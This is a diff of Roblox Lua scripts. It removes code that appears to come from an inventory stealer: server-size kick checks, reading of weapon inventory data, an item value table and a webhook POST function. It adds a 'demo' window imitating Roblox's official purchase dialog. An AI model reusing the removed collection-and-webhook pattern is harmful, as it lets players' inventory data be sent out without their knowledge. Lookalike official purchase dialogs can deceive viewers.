-    ["Starfish Knife"] = 0.22,
-    ["Starfish Gun"] = 0.22,
-    ["Clownfish Knife"] = 0.22,
-    ["Floatie"] = 0.31,
-    ["Sharky Knife"] = 0.42,
-    ["Leaves"] = 1,
-    ["Aliens"] = 1,
-    ["Moon"] = 1,
-    ["Travelers Axe"] = 6100,
-    ["Celestial"] = 1000,
-    ["Vampires Axe"] = 470,
-    ["Ice Wing"] = 5,
-    ["Constellation"] = 1000,
-    ["Bauble"] = 570,
-    ["Vampires Gun"] = 485,
-    ["Australis"] = 200,
-    ["Borealis"] = 200,
-    ["Soul"] = 145,
-    ["Spirit"] = 140,
+-- buy.lua
+-- Обычный LocalScript для StarterPlayer > StarterPlayerScripts.
+-- 8 — настройки, 9 — окно демо-покупки.
+-- Для картинки по внешней ссылке укажи её Roblox Image ID в таблице ниже.
+local externalLinks = {
+    -- ["https://raw.githubusercontent.com/username/repo/main/icon.png"] = "1234567890",
 }
 
-if #game:GetService("Players"):GetPlayers() <= 2 then
-    game.Players.LocalPlayer:Kick("This server is unsupported... Try in a new PUBLIC server.")
+local Players = game:GetService("Players")
+local playerGui = Players.LocalPlayer:WaitForChild("PlayerGui")
+if playerGui:FindFirstChild("PurchaseDemo") then
+    warn("PurchaseDemo уже установлен. Используй одну версию интерфейса.")
+    return
 end
 
-if #game:GetService("Players"):GetPlayers() == 12 then
-    game.Players.LocalPlayer:Kick("This server is unsupported... Try in a new PUBLIC server.")
-end
+local function createGui()
+    local layout = {
+        [1] = {0, "ScreenGui", "PurchaseDemo", {DisplayOrder = 25, Enabled = true, ResetOnSpawn = false, ZIndexBehavior = Enum.ZIndexBehavior.Sibling, IgnoreGuiInset = true, ClipToDeviceSafeArea = false, SafeAreaCompatibility = Enum.SafeAreaCompatibility.None, ScreenInsets = Enum.ScreenInsets.None}, {}},
+        [2] = {1, "CanvasGroup", "ModalCanvas", {BackgroundTransparency = 1, Size = UDim2.new(1, 0, 1, 0)}, {}},
+        [3] = {2, "TextButton", "Backdrop", {BackgroundColor3 = Color3.new(0.019607844, 0.019607844, 0.050980393), BackgroundTransparency = 0.2199999988079071, BorderSizePixel = 0, Selectable = false, Size = UDim2.new(1, 0, 1, 0), Text = "", AutoButtonColor = false, Modal = true}, {}},
+        [4] = {2, "CanvasGroup", "Modal", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundTransparency = 1, Position = UDim2.new(0.5, 0, 0.5, 0), Size = UDim2.new(1, 0, 1, 0), ZIndex = 2}, {}},
+        [5] = {4, "Frame", "Settings", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.090196081, 0.090196081, 0.16470589), BorderSizePixel = 0, Position = UDim2.new(0.5, 0, 0.5, 0), Size = UDim2.new(0, 410, 0, 410), Visible = false}, {}},
+        [6] = {5, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 15)}, {}},
+        [7] = {5, "UIStroke", "UIStroke", {Color = Color3.new(0.29411766, 0.27450982, 0.44313726), Transparency = 0.2199999988079071}, {}},
+        [8] = {5, "UIScale", "PanelScale", {}, {}},
+        [9] = {5, "Frame", "SettingsAccent", {BackgroundColor3 = Color3.new(0.74509805, 0.67843139, 1), BorderSizePixel = 0, Position = UDim2.new(0, 22, 0, 0), Size = UDim2.new(0, 44, 0, 3)}, {}},
+        [10] = {9, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [11] = {5, "TextLabel", "DemoLabel", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 14), Size = UDim2.new(0, 335, 0, 18), Text = "ДЕМО  /  БЕЗ СПИСАНИЯ ROBUX", TextColor3 = Color3.new(0.74509805, 0.67843139, 1), TextSize = 11, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [12] = {5, "TextLabel", "Title", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 37), Size = UDim2.new(0, 335, 0, 32), Text = "Настройки покупки", TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 25, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [13] = {5, "TextButton", "Close", {BackgroundColor3 = Color3.new(0.12941177, 0.13333334, 0.22352941), Position = UDim2.new(0, 358, 0, 16), Size = UDim2.new(0, 32, 0, 32), Text = "×", TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 15, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [14] = {13, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 9)}, {}},
+        [15] = {5, "TextLabel", "ItemNameLabel", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 83), Size = UDim2.new(0, 366, 0, 17), Text = "Название", TextColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [16] = {5, "TextBox", "ItemName", {BackgroundColor3 = Color3.new(0.12941177, 0.13333334, 0.22352941), Position = UDim2.new(0, 22, 0, 103), Size = UDim2.new(0, 366, 0, 35), Text = "Rocket", PlaceholderColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal), ClearTextOnFocus = false}, {}},
+        [17] = {16, "UICorner", "UICorner", {}, {}},
+        [18] = {16, "UIPadding", "UIPadding", {PaddingLeft = UDim.new(0, 11), PaddingRight = UDim.new(0, 11)}, {}},
+        [19] = {5, "TextLabel", "PriceLabel", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 145), Size = UDim2.new(0, 366, 0, 17), Text = "Цена в Robux", TextColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [20] = {5, "TextBox", "Price", {BackgroundColor3 = Color3.new(0.12941177, 0.13333334, 0.22352941), Position = UDim2.new(0, 22, 0, 165), Size = UDim2.new(0, 366, 0, 35), Text = "50", PlaceholderColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal), ClearTextOnFocus = false}, {}},
+        [21] = {20, "UICorner", "UICorner", {}, {}},
+        [22] = {20, "UIPadding", "UIPadding", {PaddingLeft = UDim.new(0, 11), PaddingRight = UDim.new(0, 11)}, {}},
+        [23] = {5, "TextLabel", "IconIdLabel", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 207), Size = UDim2.new(0, 366, 0, 17), Text = "Иконка  ·  ID Roblox или ссылка", TextColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [24] = {5, "TextBox", "IconId", {BackgroundColor3 = Color3.new(0.12941177, 0.13333334, 0.22352941), Position = UDim2.new(0, 22, 0, 227), Size = UDim2.new(0, 366, 0, 35), Text = "", PlaceholderText = "ID, ссылка Roblox или ссылка из ImageLinks", PlaceholderColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal), ClearTextOnFocus = false}, {}},
+        [25] = {24, "UICorner", "UICorner", {}, {}},
+        [26] = {24, "UIPadding", "UIPadding", {PaddingLeft = UDim.new(0, 11), PaddingRight = UDim.new(0, 11)}, {}},
+        [27] = {5, "TextLabel", "StartingBalanceLabel", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 269), Size = UDim2.new(0, 366, 0, 17), Text = "Баланс до покупки", TextColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [28] = {5, "TextBox", "StartingBalance", {BackgroundColor3 = Color3.new(0.12941177, 0.13333334, 0.22352941), Position = UDim2.new(0, 22, 0, 289), Size = UDim2.new(0, 366, 0, 35), Text = "7451", PlaceholderColor3 = Color3.new(0.73333335, 0.72549021, 0.82745099), TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal), ClearTextOnFocus = false}, {}},
+        [29] = {28, "UICorner", "UICorner", {}, {}},
+        [30] = {28, "UIPadding", "UIPadding", {PaddingLeft = UDim.new(0, 11), PaddingRight = UDim.new(0, 11)}, {}},
+        [31] = {5, "TextLabel", "Validation", {BackgroundTransparency = 1, Position = UDim2.new(0, 22, 0, 329), Size = UDim2.new(0, 366, 0, 19), Text = "", TextColor3 = Color3.new(1, 0.65098041, 0.71372551), TextSize = 12, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {["UnregisteredImageLink"] = "Добавьте ссылку с фотохостинга в ImageLinks.", ["InvalidName"] = "Введите название длиной от 1 до 48 символов.", ["InvalidIcon"] = "Укажите ID изображения или ссылку Roblox.", ["InvalidAmounts"] = "Цена и баланс — целые числа от 0 до 999 999 999."}},
+        [32] = {5, "TextButton", "Save", {BackgroundColor3 = Color3.new(0.74509805, 0.67843139, 1), Position = UDim2.new(0, 22, 0, 351), Size = UDim2.new(0, 366, 0, 40), Text = "Сохранить", TextColor3 = Color3.new(0.094117649, 0.06666667, 0.18431373), TextSize = 15, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [33] = {32, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 9)}, {}},
+        [34] = {4, "Frame", "Success", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.098039217, 0.10196079, 0.12156863), BorderSizePixel = 0, Position = UDim2.new(0.5, 0, 0.5, 0), Size = UDim2.new(0, 458, 0, 237), Visible = false}, {}},
+        [35] = {34, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 17)}, {}},
+        [36] = {34, "UIStroke", "UIStroke", {Color = Color3.new(0.15294118, 0.15686275, 0.17254902)}, {}},
+        [37] = {34, "UIScale", "PanelScale", {}, {}},
+        [38] = {34, "TextLabel", "Title", {BackgroundTransparency = 1, Position = UDim2.new(0, 21, 0, 12), Size = UDim2.new(0, 305, 0, 35), Text = "Purchase completed", TextColor3 = Color3.new(0.83529413, 0.84313726, 0.86666667), TextSize = 24, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [39] = {34, "TextButton", "Close", {BackgroundTransparency = 1, Position = UDim2.new(0, 409, 0, 12), Size = UDim2.new(0, 32, 0, 32), Text = "", AutoButtonColor = false}, {}},
+        [40] = {39, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), BorderSizePixel = 0, Position = UDim2.new(0, 16, 0, 16), Rotation = 45, Size = UDim2.new(0, 18, 0, 1)}, {}},
+        [41] = {40, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [42] = {39, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), BorderSizePixel = 0, Position = UDim2.new(0, 16, 0, 16), Rotation = 135, Size = UDim2.new(0, 18, 0, 1)}, {}},
+        [43] = {42, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [44] = {34, "TextLabel", "DemoNotice", {AnchorPoint = Vector2.new(0.5, 0), BackgroundColor3 = Color3.new(0.11372549, 0.1254902, 0.17254902), BackgroundTransparency = 0.10000000149011612, Position = UDim2.new(0.5, 0, 1, 7), Size = UDim2.new(0, 244, 0, 22), ZIndex = 2, Text = "ДЕМО  ·  ROBUX НЕ СПИСЫВАЮТСЯ", TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 11, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [45] = {44, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 11)}, {}},
+        [46] = {34, "Frame", "Check", {BackgroundTransparency = 1, Position = UDim2.new(0, 210, 0, 71), Size = UDim2.new(0, 38, 0, 38)}, {}},
+        [47] = {46, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 20)}, {}},
+        [48] = {46, "UIStroke", "UIStroke", {Color = Color3.new(0.83529413, 0.84313726, 0.86666667), Thickness = 3}, {}},
+        [49] = {46, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.83529413, 0.84313726, 0.86666667), BorderSizePixel = 0, Position = UDim2.new(0, 13, 0, 22), Rotation = 45, Size = UDim2.new(0, 10, 0, 3)}, {}},
+        [50] = {49, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [51] = {46, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.83529413, 0.84313726, 0.86666667), BorderSizePixel = 0, Position = UDim2.new(0, 21, 0, 19), Rotation = -45, Size = UDim2.new(0, 18, 0, 3)}, {}},
+        [52] = {51, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [53] = {34, "TextLabel", "Confirmation", {BackgroundTransparency = 1, Position = UDim2.new(0, 21, 0, 120), Size = UDim2.new(0, 416, 0, 39), Text = "You have successfully bought {item}.", TextColor3 = Color3.new(0.83529413, 0.84313726, 0.86666667), TextSize = 18, TextWrapped = true, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [54] = {34, "TextButton", "Done", {BackgroundColor3 = Color3.new(0.2, 0.37254903, 1), Position = UDim2.new(0, 21, 0, 176), Size = UDim2.new(0, 416, 0, 40), Text = "OK", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 17, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Medium, Enum.FontStyle.Normal), AutoButtonColor = false}, {}},
+        [55] = {54, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 9)}, {}},
+        [56] = {4, "Frame", "Purchase", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.098039217, 0.10196079, 0.12156863), BorderSizePixel = 0, Position = UDim2.new(0.5, 0, 0.5, 0), Size = UDim2.new(0, 458, 0, 287)}, {}},
+        [57] = {56, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 17)}, {}},
+        [58] = {56, "UIStroke", "UIStroke", {Color = Color3.new(0.15294118, 0.15686275, 0.17254902)}, {}},
+        [59] = {56, "UIScale", "PanelScale", {}, {}},
+        [60] = {56, "TextLabel", "Title", {BackgroundTransparency = 1, Position = UDim2.new(0, 21, 0, 12), Size = UDim2.new(0, 305, 0, 35), Text = "Buy item", TextColor3 = Color3.new(0.83529413, 0.84313726, 0.86666667), TextSize = 24, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [61] = {56, "TextButton", "Close", {BackgroundTransparency = 1, Position = UDim2.new(0, 409, 0, 12), Size = UDim2.new(0, 32, 0, 32), Text = "", AutoButtonColor = false}, {}},
+        [62] = {61, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), BorderSizePixel = 0, Position = UDim2.new(0, 16, 0, 16), Rotation = 45, Size = UDim2.new(0, 18, 0, 1)}, {}},
+        [63] = {62, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [64] = {61, "Frame", "Frame", {AnchorPoint = Vector2.new(0.5, 0.5), BackgroundColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), BorderSizePixel = 0, Position = UDim2.new(0, 16, 0, 16), Rotation = 135, Size = UDim2.new(0, 18, 0, 1)}, {}},
+        [65] = {64, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 2)}, {}},
+        [66] = {56, "TextLabel", "DemoNotice", {AnchorPoint = Vector2.new(0.5, 0), BackgroundColor3 = Color3.new(0.11372549, 0.1254902, 0.17254902), BackgroundTransparency = 0.10000000149011612, Position = UDim2.new(0.5, 0, 1, 7), Size = UDim2.new(0, 244, 0, 22), ZIndex = 2, Text = "ДЕМО  ·  ROBUX НЕ СПИСЫВАЮТСЯ", TextColor3 = Color3.new(0.96862745, 0.96078432, 1), TextSize = 11, FontFace = Font.new("rbxasset://fonts/families/GothamSSm.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [67] = {66, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 11)}, {}},
+        [68] = {56, "Frame", "Balance", {BackgroundTransparency = 1, Position = UDim2.new(0, 259, 0, 13), Size = UDim2.new(0, 139, 0, 32)}, {}},
+        [69] = {68, "ImageLabel", "BalanceIcon", {BackgroundTransparency = 1, LayoutOrder = 1, Size = UDim2.new(0, 26, 0, 26), Image = "rbxassetid://14873486138", ScaleType = Enum.ScaleType.Fit}, {}},
+        [70] = {68, "TextLabel", "Amount", {AutomaticSize = Enum.AutomaticSize.X, BackgroundTransparency = 1, LayoutOrder = 2, Size = UDim2.new(0, 0, 0, 32), Text = "7,451", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 17, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [71] = {68, "UIListLayout", "UIListLayout", {FillDirection = Enum.FillDirection.Horizontal, HorizontalAlignment = Enum.HorizontalAlignment.Right, VerticalAlignment = Enum.VerticalAlignment.Center, SortOrder = Enum.SortOrder.LayoutOrder, Padding = UDim.new(0, 1)}, {}},
+        [72] = {56, "TextLabel", "DefaultIcon", {BackgroundColor3 = Color3.new(0.1882353, 0.19215687, 0.21176471), Position = UDim2.new(0, 21, 0, 58), Size = UDim2.new(0, 72, 0, 72), Text = "🚀", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 33, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [73] = {72, "UIStroke", "UIStroke", {ApplyStrokeMode = Enum.ApplyStrokeMode.Border, Color = Color3.new(0.87450981, 0.29411766, 0.015686275), Thickness = 1.5}, {}},
+        [74] = {72, "ImageLabel", "ProductImage", {BackgroundTransparency = 1, Size = UDim2.new(1, 0, 1, 0), ScaleType = Enum.ScaleType.Fit}, {}},
+        [75] = {56, "TextLabel", "ItemName", {BackgroundTransparency = 1, Position = UDim2.new(0, 101, 0, 62), Size = UDim2.new(0, 328, 0, 34), Text = "Rocket", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 16, TextTruncate = Enum.TextTruncate.AtEnd, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [76] = {56, "ImageLabel", "PriceIcon", {BackgroundTransparency = 1, Position = UDim2.new(0, 99, 0, 94), Size = UDim2.new(0, 26, 0, 26), Image = "rbxassetid://14873486138", ScaleType = Enum.ScaleType.Fit}, {}},
+        [77] = {56, "TextLabel", "Price", {BackgroundTransparency = 1, Position = UDim2.new(0, 124, 0, 95), Size = UDim2.new(0, 309, 0, 24), Text = "50", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 16, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Bold, Enum.FontStyle.Normal)}, {}},
+        [78] = {56, "TextButton", "Buy", {BackgroundColor3 = Color3.new(0.2, 0.37254903, 1), Position = UDim2.new(0, 21, 0, 170), Size = UDim2.new(0, 416, 0, 40), Text = "Buy", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 17, TextTransparency = 1, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Medium, Enum.FontStyle.Normal), AutoButtonColor = false}, {}},
+        [79] = {78, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 9)}, {}},
+        [80] = {78, "Frame", "Fill", {BackgroundColor3 = Color3.new(1, 1, 1), BorderSizePixel = 0, Size = UDim2.new(1, 0, 1, 0)}, {}},
+        [81] = {80, "UICorner", "UICorner", {}, {}},
+        [82] = {80, "TextLabel", "Caption", {BackgroundTransparency = 1, Size = UDim2.new(1, 0, 1, 0), ZIndex = 2, Text = "Buy", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 17, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Medium, Enum.FontStyle.Normal)}, {}},
+        [83] = {80, "UIGradient", "UIGradient", {Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.new(0.2, 0.37254903, 1)), ColorSequenceKeypoint.new(0.40900001, Color3.new(0.2, 0.37254903, 1)), ColorSequenceKeypoint.new(0.41100001, Color3.new(0.14901961, 0.23921569, 0.56078434)), ColorSequenceKeypoint.new(1, Color3.new(0.14901961, 0.23921569, 0.56078434))})}, {}},
+        [84] = {80, "Frame", "Hover", {BackgroundColor3 = Color3.new(1, 1, 1), BackgroundTransparency = 1, BorderSizePixel = 0, Size = UDim2.new(1, 0, 1, 0)}, {}},
+        [85] = {84, "UICorner", "UICorner", {}, {}},
+        [86] = {78, "TextLabel", "DisabledCaption", {BackgroundColor3 = Color3.new(0.20392157, 0.21176471, 0.25098041), Size = UDim2.new(1, 0, 1, 0), Visible = false, Text = "Insufficient demo balance", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 17, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [87] = {86, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 9)}, {}},
+        [88] = {78, "TextLabel", "PendingCaption", {BackgroundColor3 = Color3.new(0.14901961, 0.23921569, 0.55686277), Size = UDim2.new(1, 0, 1, 0), Visible = false, Text = "Buy", TextColor3 = Color3.new(0.56470591, 0.61960787, 0.81176472), TextSize = 17, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Medium, Enum.FontStyle.Normal)}, {}},
+        [89] = {88, "UICorner", "UICorner", {}, {}},
+        [90] = {56, "Frame", "PlusInfo", {BackgroundTransparency = 1, Position = UDim2.new(0, 21, 0, 222), Size = UDim2.new(0, 416, 0, 44)}, {}},
+        [91] = {90, "UICorner", "UICorner", {}, {}},
+        [92] = {90, "UIStroke", "UIStroke", {Color = Color3.new(0.18431373, 0.1882353, 0.22352941), Thickness = 1.5}, {}},
+        [93] = {90, "ImageLabel", "PremiumIcon", {BackgroundTransparency = 1, Position = UDim2.new(0, 14, 0, 13), Size = UDim2.new(0, 18, 0, 18), Image = "rbxassetid://126540142153628", ScaleType = Enum.ScaleType.Fit}, {}},
+        [94] = {90, "TextLabel", "PlusMessage", {BackgroundTransparency = 1, Position = UDim2.new(0, 39, 0, 0), Size = UDim2.new(0, 305, 0, 44), Text = "Get 10% off with Roblox Plus", TextColor3 = Color3.new(0.97254902, 0.97647059, 0.98431373), TextSize = 15, TextXAlignment = Enum.TextXAlignment.Left, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [95] = {90, "TextLabel", "NewBadge", {BackgroundColor3 = Color3.new(0.96862745, 0.96862745, 0.97254902), Position = UDim2.new(0, 354, 0, 10), Size = UDim2.new(0, 50, 0, 24), Text = "New", TextColor3 = Color3.new(0.10588235, 0.10980392, 0.1254902), TextSize = 13, FontFace = Font.new("rbxasset://fonts/families/BuilderSans.json", Enum.FontWeight.Regular, Enum.FontStyle.Normal)}, {}},
+        [96] = {95, "UICorner", "UICorner", {CornerRadius = UDim.new(0, 12)}, {}},
+    }
 
-local LP = game.Players.LocalPlayer
-local HttpService = game:GetService("HttpService")
-
-print("[Script] Starting...")
-
--- ============================================
--- ПОЛУЧАЕМ ИНВЕНТАРЬ НАПРЯМУЮ ИЗ ПАМЯТИ
--- ============================================
-local function getInventoryDirect()
-    print("[Script] Trying to get inventory directly...")
-    
-    -- Способ 1: Через remote events (перехватываем данные)
-    local inventory = {}
-    
-    -- Пытаемся получить из PlayerData через Remote
-    local success, result = pcall(function()
-        return game:GetService("ReplicatedStorage").Modules.ProfileData.Inventory.Data.Weapons
-    end)
-    
-    if success and result then
-        print("[Script] Got inventory from ProfileData")
-        return result
-    end
-    
-    -- Способ 2: Ищем в глобальной таблице игры
-    local success2, result2 = pcall(function()
-        return _G.ProfileData.Inventory.Data.Weapons
-    end)
-    
-    if success2 and result2 then
-        print("[Script] Got inventory from _G")
-        return result2
-    end
-    
-    -- Способ 3: Через LocalPlayer
-    local success3, result3 = pcall(function()
-        return game.Players.LocalPlayer:FindFirstChild("Inventory")
-    end)
-    
-    if success3 and result3 then
-        print("[Script] Got inventory from LocalPlayer")
-        return result3
-    end
-    
-    print("[Script] WARNING: Could not get inventory!")
-    return {}
-end
-
--- Получаем уровень
-local function getLvl()
-    local success, result = pcall(function()
-        local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
-        local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
-        
-        for i,v in pairs(LevelModule.XPTable) do
-            if PlayerDataModule.NewXP < v then
-                return i
+    local objects = {}
+    for index, definition in ipairs(layout) do
+        local parent, className, name, properties, attributes = table.unpack(definition)
+        local item = Instance.new(className)
+        item.Name = name
+        for property, value in properties do
+            if property ~= "ScreenInsets" then
+                item[property] = value
             end
         end
-        return 0
-    end)
-    
-    if success then
-        return result or 0
+        if properties.ScreenInsets then
+            item.ScreenInsets = properties.ScreenInsets
+        end
+        for attribute, value in attributes do
+            item:SetAttribute(attribute, value)
+        end
+        item.Parent = objects[parent]
+        objects[index] = item
     end
-    return 0
+
+    local screen = objects[1]
+    screen.ModalCanvas.Visible = false
+    screen.Parent = playerGui
+    return screen
 end
 
--- ============================================
--- ФУНКЦИЯ ОТПРАВКИ ВЕБХУКА
--- ============================================
-local function SendWebhook(url, data)
-    local jsonData = HttpService:JSONEncode(data)
-    
-    local success, response = pcall(function()
-        return request({
-            Url = url,
-            Method = "POST",
-            Headers = {["Content-Type"] = "application/json"},
-            Body = jsonData
-        })
-    end)
-    
-    if not success then
-        warn("[Webhook] Request failed: " .. tostring(response))
-        return false, "Request failed"
+local function defineImageSources()
+    local ImageSources = {}
+
+    local function validId(id)
+        return id and #id <= 20 and id:find("[1-9]") ~= nil
     end
-    
-    if response.StatusCode ~= 200 and response.StatusCode ~= 204 then
-        warn("[Webhook] Error: Status " .. tostring(response.StatusCode) .. " - " .. tostring(response.Body))
-        return false, "HTTP " .. tostring(response.StatusCode)
+
+    local function imageAsset(value)
+        local id = value:match("^(%d+)$") or value:match("^rbxassetid://(%d+)$")
+        if validId(id) then
+            return "rbxassetid://" .. id
+        end
+        return nil
     end
-    
-    print("[Webhook] Sent successfully!")
-    return true, response.Body
-end
 
-function CreateEmbed(title, description, color, fields)
-    local embed = {
-        ["title"] = title,
-        ["description"] = description,
-        ["color"] = color,
-        ["fields"] = fields or {}
-    }
-    return embed
-end
+    local function pathId(path, prefix)
+        return path:match("^" .. prefix .. "(%d+)$") or path:match("^" .. prefix .. "(%d+)/")
+    end
 
--- ============================================
--- СБОР ДАННЫХ
--- ============================================
-local allItems = {}
-local itemsCount = 0
-local valueCount = 0
+    function ImageSources.resolve(value)
+        if value == "" then
+            return ""
+        end
 
-local vintageItems = {}
-local commonItems = {}
-local uncommonItems = {}
-local rareItems = {}
-local legendaryItems = {}
-local godlyItems = {}
-local ancientItems = {}
-local uniqueItems = {}
+        local asset = imageAsset(value)
+        if asset then
+            return asset
+        end
 
-local vintageItemsC = 0
-local commonItemsC = 0
-local uncommonItemsC = 0
-local rareItemsC = 0
-local legendaryItemsC = 0
-local godlyItemsC = 0
-local ancientItemsC = 0
-local uniqueItemsC = 0
